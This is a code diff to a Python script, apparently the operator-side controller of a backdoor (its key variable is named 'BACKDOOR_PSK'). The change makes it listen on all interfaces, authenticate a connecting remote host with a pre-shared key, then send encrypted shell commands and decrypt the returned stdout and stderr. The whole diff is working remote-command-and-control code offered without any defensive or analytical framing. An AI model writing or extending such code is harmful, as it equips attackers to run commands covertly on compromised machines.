@@ -8,8 +8,8 @@ import struct
 from cryptography.fernet import Fernet
 
 # Configure the client.
-SERVER_HOST = "10.0.2.2"
-SERVER_PORT = 12345
+HOST = "0.0.0.0"
+PORT = 12345
 PSK_ENV_VAR = "BACKDOOR_PSK"
 NONCE_SIZE = 32
 AUTH_TIMEOUT_SECONDS = 10
@@ -49,39 +49,43 @@ def main() -> None:
         raise SystemExit(error) from error
     fernet = fernet_from_psk(psk)
 
-    message = "Hello hello, server! This is the client."
 
-    try:
-        with socket.create_connection((SERVER_HOST, SERVER_PORT), timeout=AUTH_TIMEOUT_SECONDS) as client_socket:
-            print(f"Connected to server: {SERVER_HOST}:{SERVER_PORT}")
+    with socket.socket(socket.AF_INET, socket.SOCK_STREAM) as client_socket:
+        client_socket.bind((HOST, PORT))
+        client_socket.listen(1)
+        print(f"Client listening on {HOST}:{PORT}...")
 
-            nonce = recv_exact(client_socket, NONCE_SIZE)
+        server_socket, address = client_socket.accept()
+        print(f"Connected to server: {address}")
+
+        with server_socket:
+            nonce = recv_exact(server_socket, NONCE_SIZE)
             auth_tag = hmac.new(psk, nonce, hashlib.sha256).digest()
-            client_socket.sendall(auth_tag)
+            server_socket.sendall(auth_tag)
 
-            if recv_exact(client_socket, 2) != b"OK":
+            if recv_exact(server_socket, 2) != b"OK":
                 print("Server rejected the pre-shared key.")
                 return
 
-            encrypted_message = fernet.encrypt(message.encode("utf-8"))
-            client_socket.sendall(struct.pack("!I", len(encrypted_message)) + encrypted_message)
-            print(f"Authenticated and sent encrypted message: {message}")
-
             while True:
-              command = input("Enter command (or 'quit' to exit): ")
-              if command.lower() == 'quit':
-                break
+                command = input("Enter command (or 'quit' to exit): ")
+                if command.lower() == 'quit':
+                    break
 
-              client_socket.send(command.encode())
-              stdout = client_socket.recv(1024).decode()
-              stderr = client_socket.recv(1024).decode()
+                encrypted_command = fernet.encrypt(command.encode("utf-8"))
+                server_socket.sendall(struct.pack("!I", len(encrypted_command)) + encrypted_command)
 
-              print("Command output:")
-              print(stdout)
-              print(stderr)
-              
-    except (ConnectionError, OSError) as error:
-        print(f"Failed to connect or authenticate: {error}")
+                encrypted_stdout_size = struct.unpack("!I", recv_exact(server_socket, 4))[0]
+                encrypted_stdout = recv_exact(server_socket, encrypted_stdout_size)
+                stdout = fernet.decrypt(encrypted_stdout).decode()
+
+                encrypted_stderr_size = struct.unpack("!I", recv_exact(server_socket, 4))[0]
+                encrypted_stderr = recv_exact(server_socket, encrypted_stderr_size)
+                stderr = fernet.decrypt(encrypted_stderr).decode()
+
+                print("Command output:")
+                print(stdout)
+                print(stderr)
 
 
 if __name__ == "__main__":
